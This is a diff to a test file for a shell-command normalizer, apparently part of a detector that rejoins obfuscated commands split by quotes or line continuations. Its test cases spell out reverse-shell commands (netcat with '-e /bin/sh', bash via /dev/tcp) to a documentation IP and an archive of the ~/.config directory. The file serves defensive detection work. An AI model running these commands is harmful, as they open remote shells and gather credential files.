@@ -21,7 +21,7 @@ describe("normalized shell copies", () => {
   });
 
   it("joins a continuation and keeps the line count", () => {
-    expect(norm("nc \\\n  -e /bin/sh 203.0.113.5 4444\necho done")).toBe("nc  -e /bin/sh 203.0.113.5 4444\n\necho done");
+    expect(norm("nc \\\n  -e /bin/sh 203.0.113.5 4444\necho done")).toBe("nc   -e /bin/sh 203.0.113.5 4444\n\necho done");
   });
 
   it("counts only severe hits on a continuation after real arguments", () => {
@@ -30,6 +30,17 @@ describe("normalized shell copies", () => {
     const normalized = normalizeShell(source)!;
     expect([...normalized.severeOnly]).toEqual([1]);
     expect(normalized.changedLines.has(3)).toBe(true);
+  });
+
+  it.each([
+    ["n\\\nc -e /bin/sh 203.0.113.5 4444", "nc -e /bin/sh 203.0.113.5 4444\n"],
+    ["\\nc -e /bin/sh 203.0.113.5 4444", "nc -e /bin/sh 203.0.113.5 4444"],
+    ["''nc -e /bin/sh 203.0.113.5 4444", "nc -e /bin/sh 203.0.113.5 4444"],
+    ["nc \\\r\n-e /bin/sh 203.0.113.5 4444", "nc -e /bin/sh 203.0.113.5 4444\n"],
+    ["bash -i >& /de''v/tcp/203.0.113.5/4444 0>&1", "bash -i >& /dev/tcp/203.0.113.5/4444 0>&1"],
+    ['tar czf - "$HOME/.co""nfig"', "tar czf - ~/.config"],
+  ])("rejoins %s", (text, plain) => {
+    expect(norm(text)).toBe(plain);
   });
 
   it("leaves ordinary quoting alone", () => {
